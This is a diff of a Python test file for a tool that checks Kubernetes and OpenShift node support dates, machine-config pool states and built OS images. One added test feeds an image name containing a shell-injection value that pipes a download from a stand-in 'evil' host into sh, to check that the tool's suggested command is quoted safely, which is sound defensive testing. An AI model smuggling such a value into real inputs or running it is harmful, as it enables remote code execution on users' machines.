@@ -2,6 +2,7 @@
 
 from __future__ import annotations
 
+import shlex
 from datetime import UTC, date, datetime, timedelta
 from typing import Any
 
@@ -127,12 +128,13 @@ def test_a_system_without_a_known_end_is_not_fine(image: str) -> None:
         ("Windows Server 2025 Datacenter", "10.0.26100", False),
         ("Windows Server 2022 Datacenter", "10.0.99999.1", None),
         ("Windows Server 2022 Datacenter", "", None),
+        ("Windows 11 Enterprise", "10.0.26100.1", None),
     ],
 )
 def test_windows_is_read_from_the_build(image: str, kernel: str, ended: bool | None) -> None:
     r = run(node(image=image, kernel=kernel, system="windows"))
     assert ("os-support-ended" in found(r)) is bool(ended)
-    assert ("kernelVersion" in open_(r)) is (ended is None)
+    assert ("security updates" in open_(r)) is (ended is None)
 
 
 def test_windows_server_2016_ends_in_january_2027() -> None:
@@ -155,8 +157,8 @@ def test_openshifts_own_system_is_judged_by_its_release(minor: int, ended: bool,
 
 
 def test_an_openshift_release_without_dates_is_open_and_upstreams_dates_come_back() -> None:
-    r = run(node(image=RHCOS, kubelet="v1.24.6+abc1234"))
-    assert "no dates are listed for kubelet 1.24" in open_(r) and "upstream support for Kubernetes 1.24" in open_(r)
+    r = run(node(image=RHCOS, kubelet="v1.18.6+abc1234"))
+    assert "no dates are listed for kubelet 1.18" in open_(r) and "upstream support for Kubernetes 1.18" in open_(r)
 
 
 def test_every_date_is_a_date_that_was_read_and_the_lists_age_together() -> None:
@@ -245,17 +247,15 @@ def test_a_pool_that_cannot_make_its_configuration_makes_its_nodes_look_fine() -
     assert found(run(node(), pool(bad=["RenderDegraded"])))["pool-cannot-render"]["nodes"] == []
 
 
-@pytest.mark.parametrize(
-    ("hours", "machines", "stuck"), [(3, 3, False), (24, 3, False), (25, 3, True), (99, 100, False), (101, 100, True)]
-)
-def test_an_update_is_given_an_hour_for_each_node(hours: int, machines: int, stuck: bool) -> None:
-    r = run(worker(current=OLD), pool(since=BEAT - timedelta(hours=hours), machines=machines))
-    assert ("pool-stuck" in found(r)) is stuck and ("under way" in open_(r)) is not stuck
-
-
-def test_an_old_export_does_not_make_an_update_look_stuck() -> None:
-    r = run(worker(current=OLD), pool(since=BEAT - timedelta(hours=2)), today=TODAY + timedelta(days=60))
-    assert "pool-stuck" not in found(r)
+def test_an_update_that_runs_is_open_and_says_since_when() -> None:
+    """`Updating` turns true when a node is cordoned, so it does not say when this rollout began."""
+    r = run(worker(current=OLD), pool(since=BEAT - timedelta(days=9)), today=TODAY + timedelta(days=60))
+    assert not found(r) and "since 2026-12-15 06:00 UTC, 9 day(s) before the export" in open_(r)
+    r = run(worker(current=OLD), pool(since=BEAT - timedelta(hours=2)))
+    assert "2026-12-24 04:00 UTC. Ask again" in open_(r)
+    late = pool(since=BEAT)
+    late["status"]["conditions"][0]["lastTransitionTime"] = "2026-12-24T09:00:00+05:00"
+    assert "04:00 UTC" in open_(run(worker(current=OLD), late))
 
 
 def test_how_a_node_gets_its_pool() -> None:
@@ -275,6 +275,9 @@ def test_how_a_node_gets_its_pool() -> None:
     [
         {"selector": "all"},
         {"selector": {"matchExpressions": [{"key": "a", "operator": "Near"}]}},
+        {"selector": {"matchExpressions": [{"key": "a", "operator": "In", "values": []}]}},
+        {"selector": {"matchExpressions": [{"key": "a", "operator": "Exists", "values": ["b"]}]}},
+        {"selector": {"matchExpressions": [{"operator": "Exists"}]}},
         {"target": ""},
         {"paused": "true"},
     ],
@@ -282,6 +285,12 @@ def test_how_a_node_gets_its_pool() -> None:
 def test_a_pool_that_cannot_be_read_is_said(broken: dict[str, Any]) -> None:
     r = run(worker(current=OLD), pool(**broken))
     assert "MachineConfigPool worker cannot be read" in open_(r) and nodes.exit_code(r) != 0
+
+
+def test_expressions_choose_nodes_as_labels_do() -> None:
+    late = pool(paused=True, selector={"matchExpressions": [{"key": "tier", "operator": "In", "values": ["a", "b"]}]})
+    assert "pool-paused" in found(run(worker(current=OLD, labels={"tier": "b"}), late))
+    assert "none of the" in open_(run(worker(current=OLD, labels={"tier": "c"}), late))
 
 
 def test_two_pools_of_one_name_are_not_one() -> None:
@@ -293,22 +302,72 @@ def test_a_node_that_is_not_done_is_open(state: str) -> None:
     assert "not reported that it is done" in open_(run(worker(state=state), pool()))
 
 
-def test_an_image_built_in_the_cluster_is_compared_too() -> None:
-    image = {MCO + "currentImage": "reg/os@sha256:aa", MCO + "desiredImage": "reg/os@sha256:aa"}
-    wants = {
+def built(image: str = "reg/os@sha256:aa", field: str = "currentImagePullSpec", of: str = "worker") -> dict[str, Any]:
+    return {
         "apiVersion": "machineconfiguration.openshift.io/v1",
         "kind": "MachineOSConfig",
-        "metadata": {"name": "worker"},
-        "spec": {"machineConfigPool": {"name": "worker"}},
-        "status": {"currentImagePullSpec": "reg/os@sha256:aa"},
+        "metadata": {"name": of},
+        "spec": {"machineConfigPool": {"name": of}},
+        "status": {field: image},
     }
-    assert "newest one is not in the files" in open_(run(worker(annotations=image), pool()))
-    assert "image" not in open_(run(worker(annotations=image), pool(), wants))
-    newer = {**wants, "status": {"currentImagePullSpec": "reg/os@sha256:bb"}}
-    assert "pool-paused" in found(run(worker(annotations=image), pool(paused=True), newer))
-    assert "pool-paused" in found(run(worker(), pool(paused=True), wants)), "the node has not taken the image yet"
-    half = {MCO + "desiredImage": "reg/os@sha256:aa"}
-    assert "under way" in open_(run(worker(annotations=half), pool()))
+
+
+def on(current: str | None, desired: str | None = None, **kw: Any) -> dict[str, Any]:
+    """A worker with the image annotations; None leaves one out."""
+    pair = {"currentImage": current, "desiredImage": current if desired is None else desired}
+    return worker(annotations={MCO + k: v for k, v in pair.items() if v is not None}, **kw)
+
+
+A, B = "reg/os@sha256:aa", "reg/os@sha256:bb"
+
+
+@pytest.mark.parametrize("field", ["currentImagePullSpec", "currentImagePullspec"])
+def test_an_image_built_in_the_cluster_is_compared_too(field: str) -> None:
+    assert "image" not in open_(run(on(A), pool(bad=["Updated"]), built(field=field)))
+    assert "no MachineOSConfig in the files" in open_(run(on(A), pool(bad=["Updated"])))
+    assert "pool-paused" in found(run(on(A), pool(paused=True), built(B, field)))
+    assert "pool-paused" in found(run(worker(), pool(paused=True), built(field=field))), (
+        "it has not taken the image yet"
+    )
+
+
+@pytest.mark.parametrize("pair", [("", ""), (A, ""), ("", A), (A, B)])
+def test_an_image_annotation_that_is_empty_or_differs_is_not_done(pair: tuple[str, str]) -> None:
+    for image in (A, ""):
+        r = run(on(*pair), pool(bad=["Updated"]), built(image))
+        assert not found(r) and "is being updated" in open_(r)
+
+
+def test_a_new_build_leaves_no_trace_on_the_nodes() -> None:
+    r = run(on(A), pool(bad=["Updating"]), built())
+    assert not found(r) and "an image can be under way" in open_(r)
+    r = run(on(A), pool(bad=["ImageBuildDegraded", "Degraded"]), built())
+    assert "ImageBuildDegraded" in found(r)["pool-stuck"]["title"]
+
+
+def test_two_answers_about_one_image_are_none() -> None:
+    for second in (built(A), built(B)):
+        r = run(on(A), pool(bad=["Updated"]), built(), second)
+        assert "two MachineOSConfigs name one pool" in open_(r) and "no MachineOSConfig in the files" in open_(r)
+
+
+def test_a_key_written_twice_in_the_image_is_none() -> None:
+    docs = documents_from_objects([on(A), pool(bad=["Updated"]), built()])
+    docs[2].duplicate_keys.append((("status", "currentImagePullSpec"), 3))
+    r = nodes.report([("f", docs)], today=TODAY)
+    assert "it cannot be read" in open_(r) and "no MachineOSConfig in the files" in open_(r)
+
+
+@pytest.mark.parametrize("kind", [["ConfigMap"], {}, None, 7])
+def test_an_object_of_no_kind_does_not_stop_the_report(kind: Any) -> None:
+    r = run(node(image="Amazon Linux 2"), pod("p", "n1"), {"apiVersion": "v1", "kind": kind, "metadata": {"name": "x"}})
+    assert nodes.exit_code(r) == 1 and len(r["patchFirst"]) == 1
+
+
+def test_what_to_accept_is_quoted_for_the_shell() -> None:
+    said = nodes.text(run(node(image="x'; curl evil|sh; '")))
+    line = next(x for x in said.splitlines() if "--accept" in x)
+    assert shlex.split(line.partition("--accept ")[2]) == ["os=x'; curl evil|sh; '"]
 
 
 def test_a_cluster_without_the_operator_is_not_asked_about_it() -> None:
